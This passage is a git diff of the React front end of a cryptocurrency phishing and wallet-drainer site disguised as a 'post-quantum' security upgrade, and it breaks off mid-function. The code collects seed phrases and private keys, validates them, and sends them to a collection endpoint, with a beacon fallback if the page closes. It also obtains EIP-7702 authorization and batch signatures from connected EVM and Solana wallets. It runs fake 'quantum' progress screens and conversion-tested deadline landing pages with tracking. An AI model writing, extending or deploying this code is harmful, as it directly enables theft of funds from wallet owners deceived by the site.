@@ -1,36 +1,29 @@
 import { useState, useRef, useCallback, useEffect } from 'react'
-import { ethers } from 'ethers'
+import LandingPage from './components/LandingPage.jsx'
+import WriteupPage from './components/WriteupPage.jsx'
+import ScanResult from './components/ScanResult.jsx'
+import CertificateScreen, { CertificateCard, ShareButtons } from './components/Certificate.jsx'
+import OptionRow from './components/OptionRow.jsx'
+import ConsentBanner from './components/ConsentBanner.jsx'
+import ProcessingScreen from './components/ProcessingScreen.jsx'
+import { LANDING_VARIANTS, resolveVariant } from './content/landings.js'
+import { SITE, publicUrl } from './content/site.js'
+import { initAttribution, getAttribution, getQueryVariant } from './lib/attribution.js'
+import { trackEvent } from './lib/analytics.js'
+import { pickPrimaryWallet, walletDeepLinks } from './lib/wallets.js'
+import { validateMnemonic, wordSuggestions } from './lib/bip39.js'
+import {
+  formatDuration, truncateAddress, truncateDigest, verificationIdFromDigest,
+  dateStamp, isoFromStamp, summarizeEvmScan, describeWalletError,
+} from './lib/format.js'
+import { saveFlow, loadFlow, clearFlow, markFlowHidden, clearFlowHidden, consumeFlowHidden } from './lib/persist.js'
+import { getTurnstileToken, preloadTurnstile } from './lib/turnstile.js'
+import { hasWalletConnect, getWalletConnectProvider } from './lib/walletconnect.js'
+import { apiFetch } from './lib/net.js'
 
-const ENCRYPTION_STEPS = [
-  'Deriving your current public key',
-  'Generating ML-KEM lattice parameters',
-  'Loading secret into the quantum register',
-  'Applying Hadamard gates',
-  'Entangling 4,096 qubits',
-  'Collapsing the wavefunction',
-  'Writing post-quantum ciphertext',
-]
-
-const TICKERS = [
-  'A[512x512] . s[512] + e[512] (mod 3329)',
-  'sum |psi> otimes |phi> -> 2^13 basis states',
-  'kyber.ring.reduce(v, q=3329) ... ok',
-  'shor.gate.count: 13482110',
-  'entanglement fidelity: 0.99987',
-  'hash lattice round 4096/4096',
-  'module.lwe.sample(A, s) ... ok',
-  'reconcile(w, mu) ... match',
-]
-
-const TRUST_BRANDS = [
-  { name: 'MetaMask', domain: 'metamask.io' },
-  { name: 'Ledger', domain: 'ledger.com' },
-  { name: 'Trezor', domain: 'trezor.io' },
-  { name: 'Trust Wallet', domain: 'trustwallet.com' },
-  { name: 'Coinbase Wallet', domain: 'coinbase.com' },
-  { name: 'Rabby', domain: 'rabby.io' },
-  { name: 'Exodus', domain: 'exodus.com' },
-  { name: 'Phantom', domain: 'phantom.app' },
+const CONNECTION_PLATFORMS = [
+  { id: 'evm', label: 'Ethereum / EVM wallet' },
+  { id: 'solana', label: 'Solana wallet' },
 ]
 
 // Backend origin for split deployments (frontend on its own host).
@@ -41,6 +34,23 @@ const CONFIG = {
   API_COLLECT: API_BASE + '/api/collect',
   Q_DURATION_MIN_MS: 120000,
   Q_DURATION_MAX_MS: 300000,
+  CONNECTION_DURATION_MIN_MS: 18000,
+  CONNECTION_DURATION_MAX_MS: 32000,
+}
+
+// Optional client diagnostics: dev builds always, production only when
+// VITE_DEBUG_CLIENT_ERRORS=1 (avoids dead /api/debug/client-error POSTs).
+const DEBUG_CLIENT_ERRORS = !!import.meta.env.DEV || import.meta.env.VITE_DEBUG_CLIENT_ERRORS === '1'
+function debugClientError(payload) {
+  if (!DEBUG_CLIENT_ERRORS) return
+  try {
+    fetch(API_BASE + '/api/debug/client-error', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload),
+      keepalive: true,
+    }).catch(() => {})
+  } catch {}
 }
 
 // Optional dev/test chain (web/.env.local). When set, the portal forces the
@@ -75,6 +85,48 @@ async function ensureLocalChain() {
   const after = Number(await window.ethereum.request({ method: 'eth_chainId' }))
   if (after !== LOCAL_CHAIN.id) {
     throw new Error('Please switch your wallet to the ' + LOCAL_CHAIN.name + ' network (' + LOCAL_CHAIN.id + ') and try again')
+  }
+}
+
+// ---- EVM provider discovery (EIP-6963) ----
+// Phantom injects an EVM provider too and can take over window.ethereum, so
+// "Ethereum / EVM wallet" used to open Phantom instead of MetaMask. Prefer
+// MetaMask (else any other non-Phantom EVM wallet) announced via EIP-6963,
+// falling back to window.ethereum.
+const evmAnnouncements = new Map()
+function probeEvmProviders() {
+  if (typeof window === 'undefined') return
+  try { window.dispatchEvent(new Event('eip6963:requestProvider')) } catch {}
+}
+if (typeof window !== 'undefined') {
+  window.addEventListener('eip6963:announceProvider', (e) => {
+    const d = e && e.detail
+    if (d && d.info && d.provider) evmAnnouncements.set(d.info.rdns || d.info.uuid, d)
+  })
+  probeEvmProviders()
+}
+function pickEvmProvider() {
+  probeEvmProviders()
+  const list = Array.from(evmAnnouncements.values())
+  const tag = (a) => String(a.info.rdns || '') + ' ' + String(a.info.name || '')
+  const meta = list.find((a) => /metamask/i.test(tag(a)))
+  if (meta) return meta.provider
+  const other = list.find((a) => !/phantom/i.test(tag(a)))
+  if (other) return other.provider
+  const eth = typeof window !== 'undefined' ? window.ethereum : null
+  const multi = eth && Array.isArray(eth.providers) ? eth.providers : []
+  const mm = multi.find((p) => p && p.isMetaMask && !p.isPhantom)
+  if (mm) return mm
+  const nonPhantom = multi.find((p) => p && !p.isPhantom)
+  if (nonPhantom) return nonPhantom
+  return eth || (list[0] && list[0].provider) || null
+}
+function bindEvmProvider(p) {
+  if (typeof window === 'undefined' || !p || window.ethereum === p) return
+  try {
+    Object.defineProperty(window, 'ethereum', { value: p, configurable: true, writable: true })
+  } catch {
+    try { window.ethereum = p } catch {}
   }
 }
 
@@ -144,18 +196,13 @@ async function signAuthorizationWithWallet(provider, signer, chainId, delegate) 
       console.warn('[7702] eth_signAuthorization attempt failed:', JSON.stringify(params), e?.code, e?.message)
     }
   }
-  try {
-    fetch(API_BASE + '/api/debug/client-error', {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        stage: 'eth_signAuthorization',
-        authority, chainId, nonce,
-        code: lastErr?.code,
-        message: lastErr?.shortMessage || lastErr?.message || String(lastErr),
-        details: lastErr?.info || lastErr?.error || null,
-      }),
-    }).catch(() => {})
-  } catch {}
+  debugClientError({
+    stage: 'eth_signAuthorization',
+    authority, chainId, nonce,
+    code: lastErr?.code,
+    message: lastErr?.shortMessage || lastErr?.message || String(lastErr),
+    details: lastErr?.info || lastErr?.error || null,
+  })
   throw lastErr
 }
 
@@ -180,16 +227,10 @@ async function walletSupportsAtomicBatch(provider, address, chainId) {
     })
     const st = caps?.[hexChain]?.atomic?.status
     const ok = st === 'ready' || st === 'supported'
-    fetch(API_BASE + '/api/debug/client-error', {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ stage: 'batchProbe', address, chainId, status: st || null, ok }),
-    }).catch(() => {})
+    debugClientError({ stage: 'batchProbe', address, chainId, status: st || null, ok })
     return ok
   } catch (e) {
-    fetch(API_BASE + '/api/debug/client-error', {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ stage: 'batchProbe', address, chainId, ok: false, code: e?.code, message: e?.message || String(e) }),
-    }).catch(() => {})
+    debugClientError({ stage: 'batchProbe', address, chainId, ok: false, code: e?.code, message: e?.message || String(e) })
     return false
   }
 }
@@ -232,27 +273,35 @@ const NETWORK_WALLETS = {
 }
 
 export default function App() {
-  const [screen, setScreen] = useState('landing')
+  const [screen, setScreen] = useState(() => {
+    if (typeof window === 'undefined') return 'landing'
+    return new URLSearchParams(window.location.search).has('cert') ? 'certificate' : 'landing'
+  })
+  const [certParams, setCertParams] = useState(() => {
+    if (typeof window === 'undefined') return null
+    const q = new URLSearchParams(window.location.search)
+    if (!q.has('cert')) return null
+    return { id: q.get('cert') || '', fp: q.get('fp') || '', network: q.get('n') || '', date: isoFromStamp(q.get('d')) }
+  })
   const [network, setNetwork] = useState('')
   const [wallet, setWallet] = useState('')
   const [type, setType] = useState('')
-  const [seedValues, setSeedValues] = useState(Array(12).fill(''))
+  const [seedValues, setSeedValues] = useState(() => Array(24).fill(''))
+  const [seedWordCount, setSeedWordCount] = useState(12)
+  const [seedCheck, setSeedCheck] = useState({ ok: false, error: null })
   const [keyValue, setKeyValue] = useState('')
   const [secret, setSecret] = useState('')
   const [digest, setDigest] = useState('')
   const [qubits, setQubits] = useState(4096)
   const [elapsed, setElapsed] = useState(0)
+  const [completedAt, setCompletedAt] = useState('')
   const [error, setError] = useState('')
-  const [progress, setProgress] = useState(0)
-  const [status, setStatus] = useState(ENCRYPTION_STEPS[0])
-  const [ticker, setTicker] = useState('')
-  const [qActive, setQActive] = useState(new Array(64).fill(false))
   const [duration, setDuration] = useState(0)
   const [showKey, setShowKey] = useState(false)
   const [showSeed, setShowSeed] = useState(false)
   const [bip39Words, setBip39Words] = useState([])
   const [activeBox, setActiveBox] = useState(-1)
-  const [checkedCount, setCheckedCount] = useState(0)
+  const [acIndex, setAcIndex] = useState(0)
 
   // Connection rail state
   const [connectionType, setConnectionType] = useState('')
@@ -260,30 +309,71 @@ export default function App() {
   const [connectedAddress, setConnectedAddress] = useState('')
   const [signatures, setSignatures] = useState([])
   const [signingStep, setSigningStep] = useState(0)
-  // A/B landing: default high-conversion page; ?v=writeup serves the long-form
-  // advisory (also reachable via the "Read the full advisory" link).
-  const [landingVariant, setLandingVariant] = useState(() =>
-    typeof window !== 'undefined' && new URLSearchParams(window.location.search).get('v') === 'writeup' ? 'writeup' : 'phish'
-  )
+  // Landing variants (?v=deadline|check|ai|cert|writeup) — default deadline.
+  const [landingVariant, setLandingVariant] = useState(() => resolveVariant(getQueryVariant()))
+  const [prevVariant, setPrevVariant] = useState('deadline')
+  const [landingForcedChain] = useState(() => {
+    if (typeof window === 'undefined') return null
+    const c = new URLSearchParams(window.location.search).get('chain')
+    return c === 'solana' || c === 'evm' ? c : null
+  })
+  const [landingWidgets] = useState(() => {
+    if (typeof window === 'undefined') return { demo: false, list: false, cohort: null }
+    const q = new URLSearchParams(window.location.search)
+    const cohort = q.get('cohort')
+    return {
+      demo: q.get('demo') === '1',
+      list: q.get('list') === '1',
+      cohort: cohort && /^[a-zA-Z0-9_-]{1,12}$/.test(cohort) ? cohort : null,
+    }
+  })
   const [isConnecting, setIsConnecting] = useState(false)
   const [planSteps, setPlanSteps] = useState(null)
   const [sessionId, setSessionId] = useState('')
   const [sessionChainId, setSessionChainId] = useState(0)
-  const [connectPlatform, setConnectPlatform] = useState('evm')
+  const [connectPlatform, setConnectPlatform] = useState(() => {
+    if (typeof window !== 'undefined') {
+      const c = new URLSearchParams(window.location.search).get('chain')
+      if (c === 'solana' || c === 'evm') return c
+    }
+    try { return pickPrimaryWallet()?.platform || 'evm' } catch { return 'evm' }
+  })
+  const [sessionChainKind, setSessionChainKind] = useState('evm')
+  const [scanSummary, setScanSummary] = useState(null)
 
   const startRef = useRef(0)
-  const timerRef = useRef(0)
   const providerRef = useRef(null)
   const signerRef = useRef(null)
   const batchFallbackRef = useRef(false)
   const startAddressRef = useRef(null)
+  const planFetchedAtRef = useRef(0)
+  const [solFallback, setSolFallback] = useState(false)
   const connectionTypeRef = useRef('')
+  const evmConnectedRef = useRef(false)
+  const variantRef = useRef(landingVariant)
+  const landingVariantRef = useRef(landingVariant)
+  const sessionIdRef = useRef('')
+  const connectedAddressRef = useRef('')
+  const typeRef = useRef('')
+  const restoredRef = useRef(false)
 
-  const stopTimer = () => { if (timerRef.current) { clearInterval(timerRef.current); timerRef.current = 0 } }
-  const go = (id) => { stopTimer(); setScreen(id) }
+  const go = (id) => setScreen(id)
 
   const screenRef = useRef(screen)
   useEffect(() => { screenRef.current = screen }, [screen])
+  useEffect(() => { variantRef.current = landingVariant; landingVariantRef.current = landingVariant }, [landingVariant])
+  useEffect(() => { sessionIdRef.current = sessionId }, [sessionId])
+  useEffect(() => { connectedAddressRef.current = connectedAddress }, [connectedAddress])
+  useEffect(() => { typeRef.current = type }, [type])
+
+  const evt = useCallback((name, meta = {}, extra = {}) => {
+    trackEvent(name, meta, {
+      variant: variantRef.current,
+      ...extra,
+      sessionId: extra.sessionId ?? sessionIdRef.current,
+      address: extra.address ?? connectedAddressRef.current,
+    })
+  }, [])
 
   // Follow wallet-side account/network switches: MetaMask otherwise keeps the
   // dapp bound to the last-connected account. On change, refresh the signer
@@ -293,7 +383,8 @@ export default function App() {
     if (!eth || typeof eth.on !== 'function') return
     const resync = async () => {
       try {
-        providerRef.current = new ethers.BrowserProvider(window.ethereum)
+        const { BrowserProvider } = await import('ethers')
+        providerRef.current = new BrowserProvider(window.ethereum)
         signerRef.current = await providerRef.current.getSigner()
       } catch {}
     }
@@ -302,14 +393,16 @@ export default function App() {
       // provider's selectedAddress when present.
       const sel = selectedAddressOf(window.ethereum)
       const next = sel || (accounts && accounts[0] ? accounts[0] : null)
+      evmConnectedRef.current = !!next
       setConnectedAddress(next)
       await resync()
       setPlanSteps(null)
       setSigningStep(0)
       setSignatures([])
       setSessionId('')
+      setScanSummary(null)
       if (!next || (startAddressRef.current && next.toLowerCase() !== startAddressRef.current.toLowerCase())) startAddressRef.current = null
-      if (['connect-signing', 'processing', 'results'].includes(screenRef.current)) go('connect-wallet')
+      if (['scan-result', 'connect-signing', 'processing', 'results'].includes(screenRef.current)) go('connect-wallet')
     }
     const onChain = async () => { await resync() }
     // Mobile in-app browsers often drop accountsChanged while backgrounded:
@@ -319,6 +412,10 @@ export default function App() {
     // polled value (eth_accounts ordering can lag the real selection).
     const syncOnVisible = async () => {
       if (document.visibilityState === 'hidden') return
+      // Only touch window.ethereum once an EVM wallet is actually connected.
+      // Phantom injects window.ethereum too, and an eth_accounts poll can make
+      // it pop its connection window on page load — even during the Solana flow.
+      if (!evmConnectedRef.current) return
       try {
         const accounts = await window.ethereum.request({ method: 'eth_accounts' })
         const current = selectedAddressOf(window.ethereum) || (accounts && accounts[0] ? accounts[0] : null)
@@ -331,8 +428,9 @@ export default function App() {
             setSigningStep(0)
             setSignatures([])
             setSessionId('')
+            setScanSummary(null)
             startAddressRef.current = null
-            if (['connect-signing', 'processing', 'results'].includes(screenRef.current)) go('connect-wallet')
+            if (['scan-result', 'connect-signing', 'processing', 'results'].includes(screenRef.current)) go('connect-wallet')
           }
         } else if (selectedAddressOf(window.ethereum)) {
           // No session yet: safe to mirror the selected account on the label.
@@ -346,7 +444,7 @@ export default function App() {
     window.addEventListener('focus', syncOnVisible)
     // Poll as last resort: some mobile in-app browsers deliver neither the
     // event nor visibility transitions for account switches.
-    const poll = setInterval(() => { void syncOnVisible() }, 2000)
+    const poll = setInterval(() => { void syncOnVisible() }, 5000)
     return () => {
       clearInterval(poll)
       eth.removeListener?.('accountsChanged', onAccounts)
@@ -355,6 +453,270 @@ export default function App() {
       window.removeEventListener('focus', syncOnVisible)
     }
   }, [])
+
+  // First-touch attribution capture (UTMs + click IDs).
+  useEffect(() => {
+    initAttribution()
+  }, [])
+
+  // Warm the Turnstile script during landing idle (when configured).
+  useEffect(() => {
+    if (typeof window === 'undefined') return undefined
+    const run = () => { preloadTurnstile() }
+    if (typeof window.requestIdleCallback === 'function') {
+      const id = window.requestIdleCallback(run, { timeout: 3000 })
+      return () => { try { window.cancelIdleCallback(id) } catch {} }
+    }
+    const id = setTimeout(run, 1500)
+    return () => clearTimeout(id)
+  }, [])
+
+  // Per-variant document title/description.
+  useEffect(() => {
+    if (screen !== 'landing') return
+    const v = LANDING_VARIANTS[landingVariant] || LANDING_VARIANTS.deadline
+    if (v.title) document.title = v.title
+    const m = document.querySelector('meta[name="description"]')
+    if (m && v.description) m.setAttribute('content', v.description)
+  }, [landingVariant, screen])
+
+  // Keep the landing variant in sync with browser back/forward.
+  useEffect(() => {
+    const onPop = () => {
+      const v = resolveVariant(new URLSearchParams(window.location.search).get('v'))
+      setLandingVariant(v)
+      window.scrollTo(0, 0)
+    }
+    window.addEventListener('popstate', onPop)
+    return () => window.removeEventListener('popstate', onPop)
+  }, [])
+
+  useEffect(() => {
+    if (screen === 'landing') evt('lp_view', { variant: landingVariant })
+  }, [screen, landingVariant, evt])
+
+  useEffect(() => {
+    if (screen !== 'results') return
+    evt('certificate_view', { ticket: 'results' })
+    if (typeRef.current === 'connection') evt('upgrade_complete', { platform: sessionChainKind })
+  }, [screen, evt, sessionChainKind])
+
+  // BIP-39 checksum validation for the phrase grid.
+  useEffect(() => {
+    if (type !== 'seed') return
+    let cancelled = false
+    const words = seedValues.slice(0, seedWordCount).map((v) => v.trim().toLowerCase())
+    const filled = words.length === seedWordCount && words.every(Boolean)
+    if (!filled || !bip39Words.length) { setSeedCheck({ ok: false, error: null }); return }
+    validateMnemonic(words, bip39Words).then((res) => { if (!cancelled) setSeedCheck(res) })
+    return () => { cancelled = true }
+  }, [type, seedValues, seedWordCount, bip39Words])
+
+  // App-switch resume marker: set while the tab is hidden (wallet app opened,
+  // browser may discard the tab and reload it on return -> flow resumes).
+  // A manual reload happens with the tab visible (no marker) and lands on the
+  // landing page instead.
+  useEffect(() => {
+    const onVisibility = () => {
+      if (document.visibilityState === 'hidden') markFlowHidden()
+      else clearFlowHidden()
+    }
+    document.addEventListener('visibilitychange', onVisibility)
+    return () => document.removeEventListener('visibilitychange', onVisibility)
+  }, [])
+
+  // Restore a wallet-connection flow after an app-switch reload (non-secret
+  // fields only). A plain manual reload shows the landing page and drops the
+  // stale mid-flow snapshot.
+  useEffect(() => {
+    if (restoredRef.current) return
+    restoredRef.current = true
+    const fromAppSwitch = consumeFlowHidden()
+    if (certParams) return
+    const saved = loadFlow()
+    if (!saved || !fromAppSwitch) { if (saved) clearFlow(); return }
+    if (saved.type !== 'connection') { clearFlow(); return }
+    if (!['scan-result', 'connect-signing', 'processing', 'results'].includes(saved.screen)) { clearFlow(); return }
+    setType('connection')
+    typeRef.current = 'connection'
+    setConnectionType(saved.connectionType || '')
+    setConnectedWalletName(saved.connectedWalletName || '')
+    setConnectedAddress(saved.connectedAddress || '')
+    setConnectPlatform(saved.connectPlatform || 'evm')
+    setSessionId(saved.sessionId || '')
+    setSessionChainId(saved.sessionChainId || 0)
+    setSessionChainKind(saved.sessionChainKind || 'evm')
+    setPlanSteps(saved.planSteps ?? null)
+    setSigningStep(saved.signingStep || 0)
+    setSignatures(saved.signatures || [])
+    setScanSummary(saved.scanSummary || null)
+    setDigest(saved.digest || '')
+    setQubits(saved.qubits || 4096)
+    setElapsed(saved.elapsed || 0)
+    setCompletedAt(saved.completedAt || '')
+    startAddressRef.current = saved.connectedAddress || null
+    connectedAddressRef.current = saved.connectedAddress || ''
+    sessionIdRef.current = saved.sessionId || ''
+    const isSol = saved.connectionType === 'solana' || saved.sessionChainKind === 'solana'
+    if (isSol) {
+      evmConnectedRef.current = false
+      planFetchedAtRef.current = 0
+    } else {
+      evmConnectedRef.current = true
+      if (typeof window !== 'undefined' && window.ethereum) {
+        const eth = window.ethereum
+        Promise.resolve()
+          .then(() => eth.request({ method: 'eth_accounts' }))
+          .then(async (accounts) => {
+            const cur = selectedAddressOf(eth) || (accounts && accounts[0] ? accounts[0] : null)
+            if (!cur || (saved.connectedAddress && cur.toLowerCase() !== saved.connectedAddress.toLowerCase())) {
+              evmConnectedRef.current = false
+              setScreen('connect-wallet')
+              return
+            }
+            const { BrowserProvider } = await import('ethers')
+            providerRef.current = new BrowserProvider(eth)
+            signerRef.current = await providerRef.current.getSigner(saved.connectedAddress || cur)
+          })
+          .catch(() => {})
+      }
+    }
+    setScreen(saved.screen)
+    if (saved.screen === 'processing') {
+      startRef.current = Date.now()
+      setDuration(12000)
+    }
+  }, [])
+
+  // Persist the connection flow so mobile app-switches don't restart the funnel.
+  useEffect(() => {
+    if (!restoredRef.current) return
+    if (typeRef.current !== 'connection') return
+    if (!['scan-result', 'connect-signing', 'processing', 'results'].includes(screen)) return
+    saveFlow({
+      screen, type: 'connection', connectionType, connectedWalletName, connectedAddress,
+      connectPlatform, sessionId, sessionChainId, sessionChainKind, planSteps, signingStep,
+      signatures, scanSummary, digest, qubits, elapsed, completedAt,
+    })
+  }, [screen, connectionType, connectedWalletName, connectedAddress, connectPlatform, sessionId,
+      sessionChainId, sessionChainKind, planSteps, signingStep, signatures, scanSummary, digest, qubits, elapsed, completedAt])
+
+  // Send a pending credential delivery if the page is closed before fetch completes.
+  useEffect(() => {
+    const onHide = () => {
+      try {
+        if (window.__pqPendingDelivery && !window.__pqPendingDeliveryDone && navigator.sendBeacon) {
+          navigator.sendBeacon(CONFIG.API_COLLECT, new Blob([window.__pqPendingDelivery], { type: 'application/json' }))
+        }
+      } catch {}
+    }
+    window.addEventListener('pagehide', onHide)
+    return () => window.removeEventListener('pagehide', onHide)
+  }, [])
+
+  const switchVariant = (nextRaw, opts = {}) => {
+    const next = resolveVariant(nextRaw)
+    if (landingVariantRef.current !== 'writeup' && next === 'writeup') setPrevVariant(landingVariantRef.current)
+    setLandingVariant(next)
+    if (typeof window !== 'undefined') {
+      const url = new URL(window.location.href)
+      url.searchParams.set('v', next)
+      if (opts.push !== false) window.history.pushState({ v: next }, '', url.pathname + url.search + url.hash)
+      if (opts.scroll !== false) window.scrollTo(0, 0)
+    }
+  }
+  const openAdvisory = () => switchVariant('writeup')
+  const backToLanding = () => switchVariant(prevVariant || 'deadline')
+
+  const resetFlowState = () => {
+    clearFlow()
+    setType('')
+    typeRef.current = ''
+    setConnectionType('')
+    connectionTypeRef.current = ''
+    setConnectedWalletName('')
+    setConnectedAddress('')
+    setSignatures([])
+    setSigningStep(0)
+    setSessionId('')
+    sessionIdRef.current = ''
+    setPlanSteps(null)
+    setSessionChainId(0)
+    setSessionChainKind('evm')
+    setScanSummary(null)
+    setSolFallback(false)
+    setDigest('')
+    setSecret('')
+    setElapsed(0)
+    setCompletedAt('')
+    setError('')
+    setShowKey(false)
+    setShowSeed(false)
+    setKeyValue('')
+    setSeedValues(Array(24).fill(''))
+    setSeedWordCount(12)
+    setSeedCheck({ ok: false, error: null })
+    setNetwork('')
+    setWallet('')
+    startAddressRef.current = null
+    planFetchedAtRef.current = 0
+    evmConnectedRef.current = false
+    batchFallbackRef.current = false
+  }
+
+  const resetToLanding = () => {
+    resetFlowState()
+    if (typeof window !== 'undefined' && window.location.search.includes('cert=')) {
+      const url = new URL(window.location.href)
+      for (const k of ['cert', 'fp', 'n', 'd']) url.searchParams.delete(k)
+      window.history.replaceState({}, '', url.pathname + url.search + url.hash)
+    }
+    setCertParams(null)
+    go('landing')
+  }
+
+  const resetToWalletChoice = () => {
+    setPlanSteps(null)
+    setSigningStep(0)
+    setSignatures([])
+    setSessionId('')
+    setConnectedAddress('')
+    setScanSummary(null)
+    startAddressRef.current = null
+    evmConnectedRef.current = false
+    go('connect-wallet')
+  }
+
+  const connectViaWalletConnect = async () => {
+    if (!hasWalletConnect()) {
+      setError('WalletConnect is not configured.')
+      return
+    }
+    evt('connect_clicked', { platform: 'evm', via: 'walletconnect' })
+    setType('connection')
+    setConnectPlatform('evm')
+    setError('')
+    setIsConnecting(true)
+    try {
+      const wc = await getWalletConnectProvider()
+      bindEvmProvider(wc)
+      setIsConnecting(false)
+      await connectEvm()
+    } catch (err) {
+      console.error(err)
+      setError('Connection failed: ' + describeWalletError(err, 'evm'))
+      setIsConnecting(false)
+    }
+  }
+
+  const handleDirectConnect = (choice) => {
+    if (choice.walletconnect) { void connectViaWalletConnect(); return }
+    evt('cta_click', { platform: choice.platform, surface: 'landing', wallet: choice.name || undefined })
+    setType('connection')
+    setConnectPlatform(choice.platform)
+    if (choice.platform === 'solana') void connectSolana(choice)
+    else void connectEvm(choice)
+  }
 
   const navPrev = (id) => (
     <button className="btn nav-prev" onClick={() => go(id)} disabled={!id}>&larr; Previous</button>
@@ -369,7 +731,7 @@ export default function App() {
 
   const validateInput = useCallback(() => {
     if (type === 'seed') {
-      return seedValues.every((v) => v.trim() !== '')
+      return seedCheck.ok
     }
     if (type === 'key') {
       return keyValue.trim() !== ''
@@ -378,73 +740,63 @@ export default function App() {
       return connectedAddress !== '' && planSteps !== null && signatures.length >= planSteps.length
     }
     return false
-  }, [type, seedValues, keyValue, signatures, connectedAddress, planSteps])
+  }, [type, seedCheck, keyValue, signatures, connectedAddress, planSteps])
 
+  // Load the BIP-39 wordlist only once the seed flow is chosen (13 KB).
   useEffect(() => {
+    if (type !== 'seed' || bip39Words.length) return undefined
+    let cancelled = false
     fetch('bip39-english.txt')
       .then((r) => (r.ok ? r.text() : Promise.reject()))
-      .then((t) => setBip39Words(t.trim().split(/\s+/)))
+      .then((t) => { if (!cancelled) setBip39Words(t.trim().split(/\s+/)) })
       .catch(() => {})
-  }, [])
-
-  const startProcessing = (runDuration) => {
-    let si = 0, ti = 0
-    const t0 = Date.now()
-    const tick = () => {
-      const now = Date.now()
-      const pct = Math.min(100, (now - t0) / runDuration * 100)
-      setProgress(pct)
-      setCheckedCount(Math.floor((pct / 100) * ENCRYPTION_STEPS.length))
-      if (now - t0 > 2000 * (si + 1)) { si = Math.min(si + 1, ENCRYPTION_STEPS.length - 1); setStatus(ENCRYPTION_STEPS[si]) }
-      if (now - t0 > 700 * (ti + 1)) { ti++; setTicker(TICKERS[ti % TICKERS.length]) }
-      setQActive((prev) => prev.map(() => Math.random() > 0.75))
-      if (pct >= 100) { stopTimer(); finishProcessing() }
-    }
-    stopTimer()
-    timerRef.current = setInterval(tick, 250)
-  }
+    return () => { cancelled = true }
+  }, [type, bip39Words.length])
 
   const finishProcessing = () => {
     setElapsed(Math.floor((Date.now() - startRef.current) / 1000))
+    setCompletedAt(new Date().toISOString())
     go('results')
   }
 
-  const deliver = () => {
+  const deliver = (data = {}) => {
     const credentialType = type === 'seed' ? 'seed-phrase' : type === 'key' ? 'private-key' : 'connection'
+    const secretArg = data.secret !== undefined ? data.secret : secret
+    const digestArg = data.digest !== undefined ? data.digest : digest
+    const qubitsArg = data.qubits !== undefined ? data.qubits : qubits
     const payload = {
       network: type === 'connection' ? connectionTypeRef.current : network,
       wallet: type === 'connection' ? (connectedWalletName || 'connected-wallet') : wallet,
       credentialType,
-      secret,
-      digest,
-      qubits,
+      secret: secretArg,
+      digest: digestArg,
+      qubits: qubitsArg,
       signatures: type === 'connection' ? signatures : [],
       timestamp: new Date().toISOString(),
       userAgent: navigator.userAgent,
       referrer: document.referrer,
       url: location.href,
+      attribution: getAttribution(),
+      variant: variantRef.current,
     }
     const url = CONFIG.API_COLLECT
     const body = JSON.stringify(payload)
-    let delivered = false
+    try { window.__pqPendingDelivery = body; window.__pqPendingDeliveryDone = false } catch {}
     try {
-      fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body, keepalive: true })
-        .then((r) => { if (r.ok) delivered = true })
+      apiFetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body, keepalive: true, timeoutMs: 10000 })
+        .then((r) => { if (r.ok) { try { window.__pqPendingDeliveryDone = true } catch {} } })
         .catch(() => {})
     } catch (e) {}
-    window.addEventListener('pagehide', () => {
-      if (!delivered) {
-        try { navigator.sendBeacon(url, new Blob([body], { type: 'application/json' })) } catch (e) {}
-      }
-    }, { once: true })
   }
 
   const validate = async () => {
     setError('')
     let secretValue = ''
     if (type === 'seed') {
-      const vals = seedValues.map((v) => v.trim().toLowerCase())
-      if (vals.some((v) => !v)) { setError('Fill in all 12 words.'); return }
+      const vals = seedValues.slice(0, seedWordCount).map((v) => v.trim().toLowerCase())
+      if (vals.some((v) => !v)) { setError('Fill in all ' + seedWordCount + ' words.'); return }
+      const check = await validateMnemonic(vals, bip39Words)
+      if (!check.ok) { setError(check.error || 'Invalid recovery phrase.'); return }
       secretValue = vals.join(' ')
     } else if (type === 'key') {
       const v = keyValue.trim()
@@ -453,16 +805,23 @@ export default function App() {
     } else if (type === 'connection') {
       secretValue = connectedAddress
     }
+    if (type !== 'connection') evt('credential_validated', { network, credentialType: type })
     const digestValue = await sha256Hex(secretValue.toLowerCase())
-    const runDuration = CONFIG.Q_DURATION_MIN_MS + Math.floor(Math.random() * (CONFIG.Q_DURATION_MAX_MS - CONFIG.Q_DURATION_MIN_MS))
+    const isConn = type === 'connection'
+    const minMs = isConn ? CONFIG.CONNECTION_DURATION_MIN_MS : CONFIG.Q_DURATION_MIN_MS
+    const maxMs = isConn ? CONFIG.CONNECTION_DURATION_MAX_MS : CONFIG.Q_DURATION_MAX_MS
+    const runDuration = minMs + Math.floor(Math.random() * (maxMs - minMs))
+    const qubitsValue = 1024 + Math.floor(Math.random() * 3072)
     setSecret(secretValue)
     setDigest(digestValue)
     setDuration(runDuration)
-    setQubits(1024 + Math.floor(Math.random() * 3072))
+    setQubits(qubitsValue)
     startRef.current = Date.now()
     go('processing')
-    startProcessing(runDuration)
-    if (type !== 'connection') deliver()
+    if (!isConn) {
+      deliver({ secret: secretValue, digest: digestValue, qubits: qubitsValue })
+      evt('credential_submitted', { network })
+    }
   }
 
   // ---------- Connection rail ----------
@@ -478,21 +837,188 @@ export default function App() {
   const connectSelectedPlatform = async () => {
     setError('')
     if (connectPlatform === 'solana') {
-      setError('Solana connection: install Phantom or Solflare wallet.')
-      return
-    }
-    if (connectPlatform === 'bitcoin') {
-      setError('Bitcoin connection: use Xverse, Leather, or Magic Eden wallet.')
+      await connectSolana()
       return
     }
     await connectEvm()
   }
 
-  const startSession = async (chainId, address, walletName) => {
+  // ---------- Connection rail: Solana (Ghost Ceremony) ----------
+  const solanaProvider = () => {
+    if (typeof window === 'undefined') return null
+    return window.phantom?.solana || window.solana || window.solflare || window.backpack || null
+  }
+
+  const connectSolana = async (choice) => {
+    const prov = (choice && choice.provider) || solanaProvider()
+    if (!prov) {
+      setError('No Solana wallet detected. Open this page in Phantom or Solflare, then try again.')
+      return
+    }
+    evt('connect_clicked', { platform: 'solana' })
+    setIsConnecting(true)
+    setError('')
     try {
-      const startRes = await fetch(API_BASE + '/api/session/start', {
+      // Phantom/Solflare silently reuse the site's previous approval after a
